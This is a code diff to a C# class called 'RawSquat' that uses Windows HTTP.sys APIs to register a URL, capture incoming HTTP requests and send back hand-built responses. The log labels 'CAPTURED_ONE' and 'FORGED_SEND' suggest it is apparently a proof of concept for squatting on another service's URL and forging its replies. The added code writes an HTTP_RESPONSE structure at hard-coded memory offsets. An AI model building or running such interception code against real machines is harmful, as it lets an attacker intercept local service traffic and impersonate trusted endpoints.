@@ -20,6 +20,8 @@ internal static class RawSquat
     private static extern uint HttpAddUrlToUrlGroup(IntPtr urlGroup, string url, ulong urlContext, uint reserved);
     [DllImport("httpapi.dll", ExactSpelling = true)]
     private static extern uint HttpReceiveHttpRequest(IntPtr queueHandle, uint requestId, uint flags, byte[] buffer, uint bufferLength, out uint bytesReturned, IntPtr overlapped);
+    [DllImport("httpapi.dll", ExactSpelling = true)]
+    private static extern uint HttpSendHttpResponse(IntPtr queueHandle, ulong requestId, uint flags, IntPtr httpResponse, IntPtr cachePolicy, out uint bytesSent, IntPtr reserved1, uint reserved2, IntPtr overlapped, IntPtr logData);
 
     [StructLayout(LayoutKind.Sequential)]
     private struct HTTP_BINDING_INFO { public uint Flags; public IntPtr RequestQueueHandle; }
@@ -74,6 +76,21 @@ internal static class RawSquat
                     }
                 }
                 Log("CAPTURED_ONE=1");
+                try
+                {
+                    var requestId = BitConverter.ToUInt64(buf, 0);
+                    // Minimal zeroed HTTP_RESPONSE: StatusCode at offset 248 (x64: Version 4 + pad 4 + headers union 240), Reason at 256
+                    var resp = Marshal.AllocHGlobal(512);
+                    for (int z = 0; z < 512; z++) Marshal.WriteByte(resp, z, 0);
+                    Marshal.WriteInt32(resp, 248, 200);
+                    var reason = Marshal.StringToHGlobalUni("OK");
+                    Marshal.WriteIntPtr(resp, 256, reason);
+                    var send = HttpSendHttpResponse(queue, requestId, 0, resp, IntPtr.Zero, out var sent, IntPtr.Zero, 0, IntPtr.Zero, IntPtr.Zero);
+                    Log($"FORGED_SEND rc={send} err={Marshal.GetLastWin32Error()} requestId={requestId} sent={sent}");
+                    Marshal.FreeHGlobal(reason);
+                    Marshal.FreeHGlobal(resp);
+                }
+                catch (Exception ex) { Log("FORGE_EX " + ex.GetType().Name + " :: " + ex.Message); }
             }
             else
             {
